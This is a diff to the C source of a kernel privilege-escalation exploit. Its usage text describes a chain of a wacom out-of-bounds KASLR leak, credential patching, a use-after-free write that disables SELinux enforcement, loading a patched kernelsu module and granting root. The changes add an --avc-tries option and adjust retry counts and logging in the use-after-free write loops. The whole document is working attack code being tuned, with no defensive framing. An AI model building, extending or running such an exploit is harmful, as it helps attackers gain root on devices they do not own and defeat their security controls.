@@ -2959,7 +2959,7 @@ static void usage(const char *p) {
         "usage: %s [--spray N] [--spread N MS] [--cpu SPEC] [--syms PATH]\n"
         "          [--patch-delay MS] [--avc-mode newest|allcand|percan|classic]\n"
         "          [--avc-schedule MODE:ROUNDS[:DELAY],...] [--attempts N]\n"
-        "          [--ksud-mode finit_module|late-load]\n"
+        "          [--avc-tries N] [--ksud-mode finit_module|late-load]\n"
         "  Runs the full EXP chain: wacom OOB KASLR leak, kmem-trace cred\n"
         "  discovery, direct vals[] credential patch, AVC-setenforce grant,\n"
         "  patched kernelsu.ko load, ksud install and GRANT_ROOT.\n"
@@ -3119,6 +3119,7 @@ int main(int argc, char **argv) {
     long avc_mode = 0;   /* 0=newest, 1=allcand, 2=percan, 3=classic */
     long ksud_mode = 0;  /* 0=finit_module, 1=late-load */
     long attempts = 4;
+    long avc_tries = 0;  /* 0=auto: newest 4, percan 2, hybrid 1 */
     struct avc_sched_entry { int mode; int delay_ms; };
     struct avc_sched_entry avc_sched[32];
     int avc_sched_n = 0;
@@ -3238,6 +3239,12 @@ int main(int argc, char **argv) {
             if (i + 1 >= argc ||
                 parse_long_range(argv[++i], 1, 16, &attempts) != 0) {
                 fprintf(stderr, "[-] invalid --attempts (1..16)\n");
+                return 2;
+            }
+        } else if (!strcmp(argv[i], "--avc-tries")) {
+            if (i + 1 >= argc ||
+                parse_long_range(argv[++i], 0, 16, &avc_tries) != 0) {
+                fprintf(stderr, "[-] invalid --avc-tries (0..16)\n");
                 return 2;
             }
         } else if (!strcmp(argv[i], "--ksud-mode")) {
@@ -3662,7 +3669,7 @@ int main(int argc, char **argv) {
         avc_max_rounds = 4;
     else if (avc_max_rounds > 16)
         avc_max_rounds = 16;
-    printf("[*] avc: max_rounds=%d (--attempts=%ld)\n", avc_max_rounds, attempts);
+    printf("[*] avc: max_rounds=%d (--attempts=%ld) avc_tries=%ld (0=auto)\n", avc_max_rounds, attempts, avc_tries);
     for (int round = 0; round < avc_max_rounds && !avc_ok; round++) {
         struct {
             uint64_t cand[8];
@@ -3826,7 +3833,8 @@ int main(int argc, char **argv) {
                 /* newest: target the newest fresh candidate only. */
                 int ci = rep_n - 1 - (round % rep_n);
                 int wfail = 0;
-                int tries = 4;
+                int tries = (avc_tries > 0)
+                    ? (int)avc_tries : (hybrid ? 1 : 4);
 
                 for (int t = 0; t < tries && !avc_ok; t++) {
                     if (avc_direct_uaf_write(rb.cand[ci] + 28, spray_n,
@@ -3840,12 +3848,21 @@ int main(int argc, char **argv) {
                     if (write(go, "R", 1) != 1 ||
                         read_full(st, &enf, sizeof(enf)) != 0)
                         break;
-                    printf("[timing] avc round=%d mode=%s delay=%d "
-                           "elapsed=%ldms try=%d enf=%u cand=%d\n",
-                           round + 1, avc_mode_name(cur_mode), cur_delay,
-                           now_ms() - g_uaf_trigger_ts_ms, t + 1, enf, ci);
-                    printf("[*] avc: newest-cand[%d] try %d enforce=%u\n",
-                           ci, t + 1, enf);
+                    if (tries > 1) {
+                        printf("[timing] avc round=%d mode=%s delay=%d "
+                               "elapsed=%ldms try=%d enf=%u cand=%d\n",
+                               round + 1, avc_mode_name(cur_mode), cur_delay,
+                               now_ms() - g_uaf_trigger_ts_ms, t + 1, enf, ci);
+                        printf("[*] avc: newest-cand[%d] try %d enforce=%u\n",
+                               ci, t + 1, enf);
+                    } else {
+                        printf("[timing] avc round=%d mode=%s delay=%d "
+                               "elapsed=%ldms enf=%u cand=%d\n",
+                               round + 1, avc_mode_name(cur_mode), cur_delay,
+                               now_ms() - g_uaf_trigger_ts_ms, enf, ci);
+                        printf("[*] avc: newest-cand[%d] enforce=%u\n",
+                               ci, enf);
+                    }
                     if (enf == 0) avc_ok = 1;
                 }
                 if (wfail)
@@ -3876,7 +3893,8 @@ int main(int argc, char **argv) {
                 }
             } else if (cur_mode == 2) {
                 int wfail = 0;
-                int tries = 2;
+                int tries = (avc_tries > 0)
+                    ? (int)avc_tries : (hybrid ? 1 : 2);
                 int ci0 = rep_n - 1;
                 for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {
                     int ci = (ci0 - k + rep_n) % rep_n;
@@ -3893,12 +3911,21 @@ int main(int argc, char **argv) {
                             break;
                         if (read_full(st, &enf, sizeof(enf)) != 0)
                             break;
-                        printf("[timing] avc round=%d mode=%s delay=%d "
-                               "elapsed=%ldms try=%d enf=%u cand=%d\n",
-                               round + 1, avc_mode_name(cur_mode), cur_delay,
-                               now_ms() - g_uaf_trigger_ts_ms, t + 1, enf, ci);
-                        printf("[*] avc: percan[%d] try %d enforce=%u\n",
-                               ci, t + 1, enf);
+                        if (tries > 1) {
+                            printf("[timing] avc round=%d mode=%s delay=%d "
+                                   "elapsed=%ldms try=%d enf=%u cand=%d\n",
+                                   round + 1, avc_mode_name(cur_mode), cur_delay,
+                                   now_ms() - g_uaf_trigger_ts_ms, t + 1, enf, ci);
+                            printf("[*] avc: percan[%d] try %d enforce=%u\n",
+                                   ci, t + 1, enf);
+                        } else {
+                            printf("[timing] avc round=%d mode=%s delay=%d "
+                                   "elapsed=%ldms enf=%u cand=%d\n",
+                                   round + 1, avc_mode_name(cur_mode), cur_delay,
+                                   now_ms() - g_uaf_trigger_ts_ms, enf, ci);
+                            printf("[*] avc: percan[%d] enforce=%u\n",
+                                   ci, enf);
+                        }
                         if (enf == 0) avc_ok = 1;
                     }
                 }
